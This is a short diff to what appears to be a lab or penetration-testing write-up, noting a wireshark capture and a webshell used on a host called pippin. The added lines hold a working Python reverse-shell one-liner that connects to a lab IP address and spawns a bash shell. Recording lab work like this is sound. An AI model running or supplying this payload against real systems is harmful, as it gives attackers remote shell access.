@@ -25,4 +25,7 @@ After this connection had been made we were able to run a wireshark capture to s
 
 After this we moved onto pippin and leveraging an uploaded webshell to connect in a similar way.
 
+
+
+python3 -c "import sys, socket, os, pty;s=socket.socket(socket.AF_INET, socket.SOCK_STREAM);s.connect(('10.0.17.103',4449));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn('/bin/bash');"
 # Reflection
